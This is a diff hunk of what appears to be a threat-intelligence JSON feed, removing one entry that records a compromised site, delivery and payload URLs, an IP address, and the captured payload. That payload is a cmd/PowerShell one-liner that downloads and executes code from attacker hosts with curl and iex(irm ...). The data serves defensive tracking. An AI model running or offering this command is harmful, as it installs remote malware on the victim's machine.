@@ -10123,31 +10123,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxe0mz4t03ms0omleht0xk5x",
     "ScannedAt": "2026-12-08T01:23:45.445000+00:00"
-  },
-  {
-    "UrlDomain": "northwestcpaservices.com",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "192.232.216.148"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxe01u7103ir0omlcfpmw1tz",
-    "ScannedAt": "2026-12-08T01:07:19.222000+00:00"
   }
 ]
